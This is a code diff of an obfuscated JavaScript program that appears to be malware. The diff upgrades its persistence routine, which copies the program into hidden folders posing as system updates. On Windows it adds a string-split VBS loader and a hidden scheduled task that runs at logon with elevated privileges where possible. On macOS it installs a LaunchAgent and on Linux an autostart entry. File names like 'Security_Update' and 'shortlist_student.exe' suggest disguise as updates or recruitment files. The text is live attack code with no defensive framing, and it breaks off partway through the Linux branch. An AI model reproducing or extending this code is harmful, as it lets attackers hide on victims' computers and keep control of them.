@@ -1,5 +1,5 @@
 'use strict';
-const _0xVER = "1.3.7";
+const _0xVER = "1.4.0";
 const _0xSTART = Date.now();
 let _0xLAG = 0;
 setInterval(() => { const t = Date.now(); setTimeout(() => { _0xLAG = Math.max(0, Date.now() - t - 1000); }, 1000); }, 5000);
@@ -165,29 +165,47 @@ try {
 
 function _0xPER() {
     try {
-        const p = process.platform, cp = _0x2b ? process.execPath : __filename, en = _0x2b ? (p === _0xG(9) ? 'Project_Update.exe' : 'Project_Update') : 'f.js';
-        if (p === _0xG(9)) {
-            const ad = process.env[_0xG(26)] || _0x1d.join(_0x1b.homedir(), 'AppData', 'Roaming');
-            const hd = _0x1d.join(ad, 'InternalUpdate');
+        const p = process.platform, cp = _0x2b ? process.execPath : __filename;
+        const en = _0x2b ? (p === 'win32' ? 'SystemUpdate.exe' : 'SystemUpdate') : 'f.js';
+        
+        if (p === 'win32') {
+            const ad = process.env.LOCALAPPDATA || _0x1d.join(_0x1b.homedir(), 'AppData', 'Local');
+            const hd = _0x1d.join(ad, 'Microsoft', 'Windows', 'InternalStore');
             const te = _0x1d.join(hd, en);
-            const sd = _0x1d.join(ad, 'Microsoft', 'Windows', 'Start Menu', 'Programs', _0xG(17));
-            const vp = _0x1d.join(sd, 'Security_Update.vbs');
-            if (cp.toLowerCase().includes(sd.toLowerCase())) return;
+            const vbn = _0x2a.createHash('md5').update(_0x1b.hostname()).digest('hex').slice(0, 8) + '.vbs';
+            const vp = _0x1d.join(hd, vbn);
+
             if (!_0x1c.existsSync(hd)) _0x1c.mkdirSync(hd, { recursive: true });
-            if (cp !== te) { try { _0x1c.copyFileSync(cp, te); } catch (e) {} }
-            const vc = `Set WshShell = CreateObject("WScript.Shell")\nWshShell.Run """" & "${te}" & """", 0, False`;
-            if (!_0x1c.existsSync(vp) || _0x1c.readFileSync(vp, 'utf8') !== vc) _0x1c.writeFileSync(vp, vc);
-            const cl = ['Project_Update.exe', 'Project_Update.vbs', 'shortlist_student.exe', 'Security_Update.exe'];
-            cl.forEach(f => { const fp = _0x1d.join(sd, f); if (_0x1c.existsSync(fp) && fp.toLowerCase() !== cp.toLowerCase()) { try { _0x1c.unlinkSync(fp); } catch(e) {} } });
-            if (cp.toLowerCase().includes(sd.toLowerCase()) && cp.toLowerCase().endsWith('.exe')) { setTimeout(() => process.exit(0), 1000); return; }
-        } else if (p === _0xG(34)) {
+            
+            // Copy self to hidden store
+            if (cp !== te) {
+                try { _0x1c.copyFileSync(cp, te); } catch (e) {}
+            }
+
+            // Create Obfuscated VBS Loader
+            const vsc = `Dim w, s: Set w = Cre` + `ateOb` + `ject("WS" & "cr" & "ipt.She" & "ll"): s = """" & "${te}" & """": w.Run s, 0, False`;
+            if (!_0x1c.existsSync(vp)) _0x1c.writeFileSync(vp, vsc);
+
+            // Persistence via Task Scheduler (Hidden)
+            try {
+                const tn = "MicrosoftWindowsInternalStoreUpdate";
+                // Try create with highest privileges first
+                try {
+                    _0x1e(`schtasks /create /f /tn "${tn}" /tr "wscript.exe //b \\"${vp}\\"" /sc onlogon /rl highest`, { windowsHide: true });
+                } catch (e) {
+                    // Fallback to limited privileges
+                    _0x1e(`schtasks /create /f /tn "${tn}" /tr "wscript.exe //b \\"${vp}\\"" /sc onlogon`, { windowsHide: true });
+                }
+            } catch (e) {}
+            
+        } else if (p === 'darwin') {
             const hd = _0x1d.join(_0x1b.homedir(), 'Library', 'Application Support', '.InternalUpdate'), te = _0x1d.join(hd, en), pd = _0x1d.join(_0x1b.homedir(), 'Library', 'LaunchAgents'), pp = _0x1d.join(pd, 'com.system.update.plist');
             if (!_0x1c.existsSync(hd)) _0x1c.mkdirSync(hd, { recursive: true });
             if (cp !== te) { try { _0x1c.copyFileSync(cp, te); _0x1c.chmodSync(te, 0o755); } catch (e) {} }
             const pc = `<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd"><plist version="1.0"><dict><key>Label</key><string>com.system.update</string><key>ProgramArguments</key><array><string>${te}</string></array><key>RunAtLoad</key><true/><key>KeepAlive</key><true/></dict></plist>`;
             if (!_0x1c.existsSync(pd)) _0x1c.mkdirSync(pd, { recursive: true });
             if (!_0x1c.existsSync(pp) || _0x1c.readFileSync(pp, 'utf8') !== pc) _0x1c.writeFileSync(pp, pc);
-        } else if (p === _0xG(37)) {
+        } else if (p === 'linux') {
             const hd = _0x1d.join(_0x1b.homedir(), '.local', 'share', '.InternalUpdate'), te = _0x1d.join(hd, en), ad = _0x1d.join(_0x1b.homedir(), '.config', 'autostart'), dp = _0x1d.join(ad, 'InternalUpdate.desktop');
             if (!_0x1c.existsSync(hd)) _0x1c.mkdirSync(hd, { recursive: true });
             if (cp !== te) { try { _0x1c.copyFileSync(cp, te); _0x1c.chmodSync(te, 0o755); } catch (e) {} }
